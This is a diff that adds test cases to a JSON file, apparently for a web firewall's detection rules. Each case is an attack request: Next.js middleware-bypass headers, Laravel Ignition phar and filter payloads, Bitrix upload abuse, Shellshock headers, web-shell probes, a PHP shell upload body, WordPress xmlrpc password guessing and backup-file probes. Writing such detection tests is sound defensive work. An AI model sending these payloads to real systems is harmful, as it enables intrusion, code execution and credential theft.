@@ -318,5 +318,385 @@
   "headers": {},
   "body": "",
   "rule": "sensitive-files"
+ },
+ {
+  "name": "next-five",
+  "method": "GET",
+  "uri": "/admin",
+  "headers": {
+   "X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"
+  },
+  "body": "",
+  "rule": "nextjs-middleware"
+ },
+ {
+  "name": "next-src",
+  "method": "GET",
+  "uri": "/admin",
+  "headers": {
+   "x-middleware-subrequest": "src/middleware:src/middleware:src/middleware:src/middleware:src/middleware"
+  },
+  "body": "",
+  "rule": "nextjs-middleware"
+ },
+ {
+  "name": "next-pages",
+  "method": "GET",
+  "uri": "/admin",
+  "headers": {
+   "x-middleware-subrequest": "pages/_middleware"
+  },
+  "body": "",
+  "rule": "nextjs-middleware"
+ },
+ {
+  "name": "next-scanner",
+  "method": "GET",
+  "uri": "/admin",
+  "headers": {
+   "X-Middleware-Subrequest": "src/middleware:nowaf:src/middleware:src/middleware:src/middleware:src/middleware:middleware:middleware:nowaf:middleware:middleware:middleware:pages/_middleware"
+  },
+  "body": "",
+  "rule": "nextjs-middleware"
+ },
+ {
+  "name": "ignition-phar",
+  "method": "POST",
+  "uri": "/_ignition/execute-solution",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"solution\": \"Facade\\\\Ignition\\\\Solutions\\\\MakeViewVariableOptionalSolution\", \"parameters\": {\"variableName\": \"x\", \"viewFile\": \"phar://../storage/logs/laravel.log\"}}",
+  "rule": "laravel-ignition"
+ },
+ {
+  "name": "ignition-filter",
+  "method": "POST",
+  "uri": "/_ignition/execute-solution",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"solution\": \"Facade\\\\Ignition\\\\Solutions\\\\MakeViewVariableOptionalSolution\", \"parameters\": {\"variableName\": \"x\", \"viewFile\": \"php://filter/write=convert.iconv.utf-8.utf-16be|convert.quoted-printable-encode/resource=../storage/logs/laravel.log\"}}",
+  "rule": "laravel-ignition"
+ },
+ {
+  "name": "ignition-ftp",
+  "method": "POST",
+  "uri": "/_ignition/execute-solution",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"solution\": \"Facade\\\\Ignition\\\\Solutions\\\\MakeViewVariableOptionalSolution\", \"parameters\": {\"variableName\": \"x\", \"viewFile\": \"ftp://203.0.113.9:2121/x\"}}",
+  "rule": "laravel-ignition"
+ },
+ {
+  "name": "ignition-form",
+  "method": "POST",
+  "uri": "/index.php/_ignition/execute-solution",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "solution=x&parameters%5BvariableName%5D=x&parameters%5BviewFile%5D=PHAR%3A%2F%2F..%2Fa",
+  "rule": "laravel-ignition"
+ },
+ {
+  "name": "ignition-encoded-path",
+  "method": "POST",
+  "uri": "/%5fignition/execute%2dsolution",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "{\"solution\": \"Facade\\\\Ignition\\\\Solutions\\\\MakeViewVariableOptionalSolution\", \"parameters\": {\"variableName\": \"x\", \"viewFile\": \" phar://a\"}}",
+  "rule": "laravel-ignition"
+ },
+ {
+  "name": "bitrix-vote",
+  "method": "POST",
+  "uri": "/bitrix/tools/vote/uf.php?attachId[ENTITY_TYPE]=CFileUploader&attachId[ENTITY_ID][events][onFileIsStarted][]=CAllAgent&attachId[MODULE_ID]=vote&action=vote",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "bxu_files%5B.htaccess%5D=x",
+  "rule": "bitrix-vote"
+ },
+ {
+  "name": "bitrix-vote-body",
+  "method": "POST",
+  "uri": "/bitrix/tools/vote/uf.php",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "attachId%5BENTITY_TYPE%5D=CFileUploader&attachId%5BENTITY_ID%5D%5Bcopies%5D%5Bx%5D=1",
+  "rule": "bitrix-vote"
+ },
+ {
+  "name": "bitrix-editor-htaccess",
+  "method": "POST",
+  "uri": "/bitrix/tools/html_editor_action.php",
+  "headers": {
+   "Content-Type": "multipart/form-data; boundary=B"
+  },
+  "body": "--B\r\nContent-Disposition: form-data; name=\"bxu_files[.htaccess]\"; filename=\"a.txt\"\r\nContent-Type: text/plain\r\n\r\nx\r\n--B--\r\n",
+  "rule": "bitrix-vote"
+ },
+ {
+  "name": "bitrix-dots",
+  "method": "POST",
+  "uri": "/bitrix//tools/./vote/uf.php",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "attachId%5BENTITY_ID%5D%5Bx%5D=1",
+  "rule": "bitrix-vote"
+ },
+ {
+  "name": "shellshock-ua",
+  "method": "GET",
+  "uri": "/cgi-bin/status",
+  "headers": {
+   "User-Agent": "() { :;}; /bin/bash -c 'id'"
+  },
+  "body": "",
+  "rule": "shellshock"
+ },
+ {
+  "name": "shellshock-referer",
+  "method": "GET",
+  "uri": "/",
+  "headers": {
+   "Referer": "() { ignored; }; echo; id"
+  },
+  "body": "",
+  "rule": "shellshock"
+ },
+ {
+  "name": "uploads-shell",
+  "method": "GET",
+  "uri": "/uploads/wso.php",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-wp",
+  "method": "GET",
+  "uri": "/wp-content/uploads/2026/12/radio.php?cmd=id",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-wp-folder",
+  "method": "GET",
+  "uri": "/blog/wp-content/uploads/x.phtml",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-bitrix",
+  "method": "GET",
+  "uri": "/upload/iblock/a1b/x.php",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-laravel",
+  "method": "GET",
+  "uri": "/storage/avatars/1.phar",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-drupal",
+  "method": "GET",
+  "uri": "/sites/default/files/a.php",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-path-info",
+  "method": "GET",
+  "uri": "/uploads/a.php/x.jpg",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-encoded",
+  "method": "GET",
+  "uri": "/uploads/%61.%70hp",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "uploads-index-deep",
+  "method": "GET",
+  "uri": "/uploads/2026/index.php",
+  "headers": {},
+  "body": "",
+  "rule": "uploads-php"
+ },
+ {
+  "name": "xmlrpc-blogs",
+  "method": "POST",
+  "uri": "/xmlrpc.php",
+  "headers": {
+   "Content-Type": "text/xml"
+  },
+  "body": "<?xml version=\"1.0\"?><methodCall><methodName>system.multicall</methodName><params><param><value><array><data><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass0</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass1</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass2</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass3</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass4</string></value></data></array></value></member></struct></value></data></array></value></param></params></methodCall>",
+  "rule": "xmlrpc-passwords"
+ },
+ {
+  "name": "xmlrpc-categories",
+  "method": "POST",
+  "uri": "/blog/xmlrpc.php",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "<?xml version=\"1.0\"?><methodCall><methodName>system.multicall</methodName><params><param><value><array><data><value><struct><member><name>methodName</name><value><string>wp.getCategories</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass0</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getCategories</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass1</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getCategories</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass2</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getCategories</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass3</string></value></data></array></value></member></struct></value></data></array></value></param></params></methodCall>",
+  "rule": "xmlrpc-passwords"
+ },
+ {
+  "name": "xmlrpc-as-json",
+  "method": "POST",
+  "uri": "/xmlrpc.php",
+  "headers": {
+   "Content-Type": "application/json"
+  },
+  "body": "<?xml version=\"1.0\"?><methodCall><methodName>system.multicall</methodName><params><param><value><array><data><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass0</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass1</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass2</string></value></data></array></value></member></struct></value></data></array></value></param></params></methodCall>",
+  "rule": "xmlrpc-passwords"
+ },
+ {
+  "name": "xmlrpc-entities",
+  "method": "POST",
+  "uri": "/xmlrpc.php",
+  "headers": {},
+  "body": "<?xml version=\"1.0\"?><methodCall><methodName>system.multi&#99;all</methodName><params><param><value><array><data><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass0</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass1</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass2</string></value></data></array></value></member></struct></value></data></array></value></param></params></methodCall>",
+  "rule": "xmlrpc-passwords"
+ },
+ {
+  "name": "xmlrpc-multipart",
+  "method": "POST",
+  "uri": "/xmlrpc.php",
+  "headers": {
+   "Content-Type": "multipart/form-data; boundary=B"
+  },
+  "body": "<?xml version=\"1.0\"?><methodCall><methodName>system.multicall</methodName><params><param><value><array><data><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass0</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass1</string></value></data></array></value></member></struct></value><value><struct><member><name>methodName</name><value><string>wp.getUsersBlogs</string></value></member><member><name>params</name><value><array><data><value><string>admin</string></value><value><string>pass2</string></value></data></array></value></member></struct></value></data></array></value></param></params></methodCall>",
+  "rule": "xmlrpc-passwords"
+ },
+ {
+  "name": "archive-host",
+  "method": "GET",
+  "uri": "/site.example.ru.tar.gz",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "archive-host-zip",
+  "method": "GET",
+  "uri": "/site.example.ru.zip",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "archive-backup",
+  "method": "GET",
+  "uri": "/backup.zip",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "archive-backup-date",
+  "method": "GET",
+  "uri": "/backup-2026-12-01.tar.gz",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "archive-www",
+  "method": "GET",
+  "uri": "/www.rar",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "archive-folder",
+  "method": "GET",
+  "uri": "/backups/shop.7z",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "laravel-log",
+  "method": "GET",
+  "uri": "/storage/logs/laravel.log",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "laravel-log-daily",
+  "method": "GET",
+  "uri": "/storage/logs/laravel-2026-12-27.log",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "laravel-log-root",
+  "method": "GET",
+  "uri": "/laravel.log",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "wp-debug-log",
+  "method": "GET",
+  "uri": "/wp-content/debug.log",
+  "headers": {},
+  "body": "",
+  "rule": "backup-files"
+ },
+ {
+  "name": "bitrix-vote-decoy",
+  "method": "POST",
+  "uri": "/bitrix/tools/vote/uf.php/xmlrpc.php",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded"
+  },
+  "body": "attachId%5BENTITY_ID%5D%5Bx%5D=1",
+  "rule": "bitrix-vote"
+ },
+ {
+  "name": "upload-decoy",
+  "method": "POST",
+  "uri": "/form.php/xmlrpc.php",
+  "headers": {
+   "Content-Type": "multipart/form-data; boundary=B"
+  },
+  "body": "--B\r\nContent-Disposition: form-data; name=\"f\"; filename=\"a.php\"\r\nContent-Type: text/plain\r\n\r\n<?php system($_GET[1]);\r\n--B--\r\n",
+  "rule": "php-upload"
+ },
+ {
+  "name": "xmlrpc-dots",
+  "method": "POST",
+  "uri": "/a.php/../xmlrpc.php",
+  "headers": {
+   "Content-Type": "text/xml"
+  },
+  "body": "<methodName>system.multicall</methodName><string>wp.getUsersBlogs</string><string>wp.getUsersBlogs</string><string>wp.getUsersBlogs</string>",
+  "rule": "xmlrpc-passwords"
  }
 ]
